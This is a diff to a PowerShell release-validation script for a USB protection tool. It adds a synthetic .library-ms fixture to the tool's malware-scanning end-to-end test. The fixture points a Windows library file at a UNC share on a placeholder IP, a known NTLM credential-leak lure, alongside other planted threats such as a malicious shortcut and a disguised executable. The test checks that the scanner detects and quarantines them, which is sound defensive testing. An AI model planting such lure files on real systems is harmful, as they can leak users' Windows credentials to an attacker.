@@ -2,7 +2,7 @@
 #Requires -RunAsAdministrator
 <#
 .SYNOPSIS
-    Turnkey Gate G5 Windows Pilot Validation Script for USB An Toan v3.3.2 (VHDX, Physical USB, Deep Shield, Autostart & Local Web UI E2E).
+    Turnkey Gate G5 Windows Pilot Validation Script for USB An Toan v3.3.3 (VHDX, Physical USB, Deep Shield, Autostart & Local Web UI E2E).
 
 .DESCRIPTION
     Automates end-to-end Gate G5 release validation on a clean Windows 10 (1809+/LTSC) or Windows 11 x64
@@ -33,12 +33,12 @@
                 preserving canonical Root SDDL) and assert `usbat-cli.exe verify` returns exit code 3
                 (Tampered), then restore clean state.
       Step 8a : Verify audit log hash-chain via `usbat-cli.exe audit-verify --log ... --json` (exit 0).
-      Step 8b : Execute live v3.3.2 Deep Shield & Quarantine Restore E2E Test on an isolated temp sandbox dir:
+      Step 8b : Execute live v3.3.3 Deep Shield & Quarantine Restore E2E Test on an isolated temp sandbox dir:
                 `usbat-cli.exe seal` -> drop synthetic malicious `.lnk` calling `cmd.exe` + fake PE (`MZ`)
-                `.pdf` + `.url` UNC leak + `.zip` containing disguised `MZ` executable -> assert
-                `usbat-cli.exe scan` returns Infected/Tampered (exit 2/3) catching all threats -> assert
-                `usbat-cli.exe clean` quarantines threats -> assert `usbat-cli.exe safe-copy` copies ONLY
-                the clean document -> assert `usbat-cli.exe quarantine --json` + `usbat-cli.exe restore`
+                `.pdf` + `.url` UNC leak + `.zip` containing disguised `MZ` executable + `.library-ms` UNC
+                vector -> assert `usbat-cli.exe scan` returns Infected/Tampered (exit 2/3) catching all
+                threats -> assert `usbat-cli.exe clean` quarantines threats -> assert `usbat-cli.exe safe-copy`
+                copies ONLY the clean document -> assert `usbat-cli.exe quarantine --json` + `usbat-cli.exe restore`
                 round-trip succeeds cleanly.
       Step 8c : Run `deploy\gpo-wdac\Apply-USBAnToan-Baseline.ps1 -Mode Audit -WhatIf`.
       Step 8d : Execute read-only `usbat-cli.exe autostart status --json` (zero Startup folder mutation),
@@ -153,7 +153,7 @@ $ErrorActionPreference = 'Stop'
 # Constants & State Tracking
 # ==============================================================================
 $Script:ProductName    = 'USB An Toan v3.3'
-$Script:ProductVersion = '3.3.2'
+$Script:ProductVersion = '3.3.3'
 $Script:RepoRoot       = Split-Path $PSScriptRoot -Parent
 $Script:StartUtc       = (Get-Date).ToUniversalTime()
 $Script:Steps          = New-Object System.Collections.Generic.List[object]
@@ -694,7 +694,7 @@ try {
             }
 
             if ($accessDeniedLocked) {
-                # Fallback if older locked ACL denies directory listing; v3.3.2 uses Protected DACL (D:P)
+                # Fallback if older locked ACL denies directory listing; v3.3.1+ uses Protected DACL (D:P)
                 # omitting Everyone write access so Get-Acl succeeds and CHK-05/CHK-06 verify cleanly.
                 $aclEvidence += [ordered]@{
                     path            = $pathTarget
@@ -880,10 +880,12 @@ try {
         #      (2) fake PE (MZ + PE\0\0) disguised as .pdf
         #      (3) .url UNC/NTLM credential leak
         #      (4) .zip archive containing disguised MZ executable
-        $malLnkPath  = Join-Path $shieldUsbDir 'Folder_Trap.lnk'
-        $fakePdfPath = Join-Path $shieldUsbDir 'FakeInvoice.pdf'
-        $malUrlPath  = Join-Path $shieldUsbDir 'LeakTrap.url'
-        $malZipPath  = Join-Path $shieldUsbDir 'TrojanArchive.zip'
+        #      (5) .library-ms UNC/WebDAV NTLM credential leak
+        $malLnkPath   = Join-Path $shieldUsbDir 'Folder_Trap.lnk'
+        $fakePdfPath  = Join-Path $shieldUsbDir 'FakeInvoice.pdf'
+        $malUrlPath   = Join-Path $shieldUsbDir 'LeakTrap.url'
+        $malZipPath   = Join-Path $shieldUsbDir 'TrojanArchive.zip'
+        $malLibMsPath = Join-Path $shieldUsbDir 'DocsShare.library-ms'
 
         $lnkHeader = New-Object byte[] 76
         $lnkMagic = [byte[]]@(
@@ -928,7 +930,23 @@ try {
         [System.IO.File]::WriteAllBytes($zipInnerPayload, $fakePdfBytes)
         Compress-Archive -LiteralPath $zipInnerPayload -DestinationPath $malZipPath -CompressionLevel Optimal -Force
 
-        # 8b.3 Scan & assert Infected/Tampered (exit 2 or 3) catching all 4 threat types incl. .url & .zip
+        $libMsLines = @(
+            '<?xml version="1.0" encoding="UTF-8"?>',
+            '<libraryDescription xmlns="http://schemas.microsoft.com/windows/2009/library">',
+            '  <searchConnectorDescriptionList>',
+            '    <searchConnectorDescription>',
+            '      <simpleLocation><url>\\192.0.2.1\share</url></simpleLocation>',
+            '    </searchConnectorDescription>',
+            '  </searchConnectorDescriptionList>',
+            '</libraryDescription>'
+        )
+        [System.IO.File]::WriteAllText(
+            $malLibMsPath,
+            ($libMsLines -join "`r`n") + "`r`n",
+            (New-Object System.Text.UTF8Encoding($false))
+        )
+
+        # 8b.3 Scan & assert Infected/Tampered (exit 2 or 3) catching all 5 threat types incl. .url, .zip & .library-ms
         $scanRes = Invoke-CliJson -ExePath $cliExe -Arguments @(
             'scan', $shieldUsbDir,
             '--key-dir', $shieldKeyDir,
@@ -937,21 +955,25 @@ try {
         $scanVerdict = if ($scanRes.Json) { [string]$scanRes.Json.verdict } else { '' }
         $scanFindings = if ($scanRes.Json -and $null -ne $scanRes.Json.findings) { @($scanRes.Json.findings) } else { @() }
         $scanFindingsCount = $scanFindings.Count
-        if (($scanRes.ExitCode -ne 2 -and $scanRes.ExitCode -ne 3) -or ($scanVerdict -ne 'Infected' -and $scanVerdict -ne 'Tampered') -or $scanFindingsCount -lt 4) {
-            $shieldIssues.Add("scan expected exit 2/3 & verdict Infected/Tampered with >=4 findings; got exit=$($scanRes.ExitCode), verdict='$scanVerdict', findings=$scanFindingsCount")
+        if (($scanRes.ExitCode -ne 2 -and $scanRes.ExitCode -ne 3) -or ($scanVerdict -ne 'Infected' -and $scanVerdict -ne 'Tampered') -or $scanFindingsCount -lt 5) {
+            $shieldIssues.Add("scan expected exit 2/3 & verdict Infected/Tampered with >=5 findings; got exit=$($scanRes.ExitCode), verdict='$scanVerdict', findings=$scanFindingsCount")
         }
 
         $findingPaths = @($scanFindings | ForEach-Object { ([string]$_.relative_path).Replace('\', '/') })
-        $caughtUrl = @($findingPaths | Where-Object { $_ -like '*LeakTrap.url' }).Count -gt 0
-        $caughtZip = @($findingPaths | Where-Object { $_ -like '*TrojanArchive.zip' }).Count -gt 0
+        $caughtUrl   = @($findingPaths | Where-Object { $_ -like '*LeakTrap.url' }).Count -gt 0
+        $caughtZip   = @($findingPaths | Where-Object { $_ -like '*TrojanArchive.zip' }).Count -gt 0
+        $caughtLibMs = @($findingPaths | Where-Object { $_ -like '*DocsShare.library-ms' }).Count -gt 0
         if (-not $caughtUrl) {
             $shieldIssues.Add("scan did not catch .url UNC leak threat (LeakTrap.url)")
         }
         if (-not $caughtZip) {
             $shieldIssues.Add("scan did not catch .zip inner disguised MZ executable (TrojanArchive.zip)")
         }
+        if (-not $caughtLibMs) {
+            $shieldIssues.Add("scan did not catch .library-ms UNC/WebDAV NTLM threat (DocsShare.library-ms)")
+        }
 
-        # 8b.4 Clean & assert all 4 threats are quarantined and removed from root while clean doc remains
+        # 8b.4 Clean & assert all 5 threats are quarantined and removed from root while clean doc remains
         $cleanRes = Invoke-CliJson -ExePath $cliExe -Arguments @(
             'clean', $shieldUsbDir,
             '--key-dir', $shieldKeyDir,
@@ -959,10 +981,10 @@ try {
         )
         $quarantinedCount = if ($cleanRes.Json) { [int]$cleanRes.Json.quarantined_count } else { 0 }
         $quarantineDir = Join-Path $shieldUsbDir '.usbat_quarantine'
-        if ($cleanRes.ExitCode -ne 0 -or $quarantinedCount -lt 4 -or -not (Test-Path -LiteralPath $quarantineDir)) {
+        if ($cleanRes.ExitCode -ne 0 -or $quarantinedCount -lt 5 -or -not (Test-Path -LiteralPath $quarantineDir)) {
             $shieldIssues.Add("clean failed to quarantine threats (exit=$($cleanRes.ExitCode), quarantined=$quarantinedCount)")
         }
-        if ((Test-Path -LiteralPath $malLnkPath) -or (Test-Path -LiteralPath $fakePdfPath) -or (Test-Path -LiteralPath $malUrlPath) -or (Test-Path -LiteralPath $malZipPath)) {
+        if ((Test-Path -LiteralPath $malLnkPath) -or (Test-Path -LiteralPath $fakePdfPath) -or (Test-Path -LiteralPath $malUrlPath) -or (Test-Path -LiteralPath $malZipPath) -or (Test-Path -LiteralPath $malLibMsPath)) {
             $shieldIssues.Add("clean left synthetic threat file(s) in USB root")
         }
         if (-not (Test-Path -LiteralPath $cleanDocPath)) {
@@ -1003,8 +1025,8 @@ try {
         $restoreExit = -1
         $restoredRel = ''
         $restoredQName = ''
-        if ($quarRes.ExitCode -ne 0 -or $qItems.Count -lt 4) {
-            $shieldIssues.Add("quarantine --json expected exit 0 and >=4 items; got exit=$($quarRes.ExitCode), items=$($qItems.Count)")
+        if ($quarRes.ExitCode -ne 0 -or $qItems.Count -lt 5) {
+            $shieldIssues.Add("quarantine --json expected exit 0 and >=5 items; got exit=$($quarRes.ExitCode), items=$($qItems.Count)")
         } else {
             $restoredQName = [string]$qItems[0].quarantine_name
             $restoreRes = Invoke-CliJson -ExePath $cliExe -Arguments @(
@@ -1025,27 +1047,28 @@ try {
         }
 
         $shieldEvidence = [ordered]@{
-            seal_exit          = $sealRes.ExitCode
-            files_sealed       = if ($sealRes.Json) { $sealRes.Json.files_sealed } else { 0 }
-            scan_exit          = $scanRes.ExitCode
-            scan_verdict       = $scanVerdict
-            scan_findings_cnt  = $scanFindingsCount
-            caught_url_unc     = $caughtUrl
-            caught_zip_mz      = $caughtZip
-            clean_exit         = $cleanRes.ExitCode
-            quarantined_count  = $quarantinedCount
-            safe_copy_exit     = $safeCopyRes.ExitCode
-            copied_files       = $copiedNames
-            quarantine_exit    = $quarRes.ExitCode
-            quarantine_listed  = $qItems.Count
-            restore_exit       = $restoreExit
-            restored_item      = $restoredQName
-            restored_to        = $restoredRel
+            seal_exit             = $sealRes.ExitCode
+            files_sealed          = if ($sealRes.Json) { $sealRes.Json.files_sealed } else { 0 }
+            scan_exit             = $scanRes.ExitCode
+            scan_verdict          = $scanVerdict
+            scan_findings_cnt     = $scanFindingsCount
+            caught_url_unc        = $caughtUrl
+            caught_zip_mz         = $caughtZip
+            caught_library_ms_unc = $caughtLibMs
+            clean_exit            = $cleanRes.ExitCode
+            quarantined_count     = $quarantinedCount
+            safe_copy_exit        = $safeCopyRes.ExitCode
+            copied_files          = $copiedNames
+            quarantine_exit       = $quarRes.ExitCode
+            quarantine_listed     = $qItems.Count
+            restore_exit          = $restoreExit
+            restored_item         = $restoredQName
+            restored_to           = $restoredRel
         }
 
         if ($shieldIssues.Count -eq 0) {
             Record-Step -StepId 'G5-08b' -Name 'Deep Shield & Restore E2E' -Status 'PASS' `
-                -Detail "seal(1) -> drop(.lnk+MZ.pdf+.url+.zip) -> scan($scanVerdict,exit=$($scanRes.ExitCode),findings=$scanFindingsCount) -> clean(q=$quarantinedCount) -> safe-copy([$cleanDocName]) -> quarantine($($qItems.Count))+restore($restoredRel)." `
+                -Detail "seal(1) -> drop(.lnk+MZ.pdf+.url+.zip+.library-ms) -> scan($scanVerdict,exit=$($scanRes.ExitCode),findings=$scanFindingsCount) -> clean(q=$quarantinedCount) -> safe-copy([$cleanDocName]) -> quarantine($($qItems.Count))+restore($restoredRel)." `
                 -Evidence $shieldEvidence
         } else {
             Record-Step -StepId 'G5-08b' -Name 'Deep Shield & Restore E2E' -Status 'FAIL' `
@@ -1208,7 +1231,7 @@ try {
         target_drive   = $driveMeta
         cleanup_status = $cleanupStatus
         guidance       = if ($Script:PartialVirtual) {
-            'VHDX validated binary execution, keygen, Pre-Flight Safety Guard non-USB block (ERR-03), audit-verify, live Deep Shield v3.3 E2E (seal/scan .lnk+MZ+.url+.zip/clean/safe-copy/quarantine/restore), read-only autostart status + list-usb + ui --smoke-test loopback security & 1-click API gate, and baseline -WhatIf. Re-run with -PhysicalDriveLetter <X> on a dedicated test USB flash drive (or VM USB-controller passthrough) to complete full Gate G5 NTFS provisioning + ACL + tamper checks.'
+            'VHDX validated binary execution, keygen, Pre-Flight Safety Guard non-USB block (ERR-03), audit-verify, live Deep Shield v3.3 E2E (seal/scan .lnk+MZ+.url+.zip+.library-ms/clean/safe-copy/quarantine/restore), read-only autostart status + list-usb + ui --smoke-test loopback security & 1-click API gate, and baseline -WhatIf. Re-run with -PhysicalDriveLetter <X> on a dedicated test USB flash drive (or VM USB-controller passthrough) to complete full Gate G5 NTFS provisioning + ACL + tamper checks.'
         } else {
             'Full Gate G5 validation executed (including Deep Shield v3.3, Quarantine Restore, read-only Autostart status, and Local Web UI 1-click smoke-test E2E).'
         }
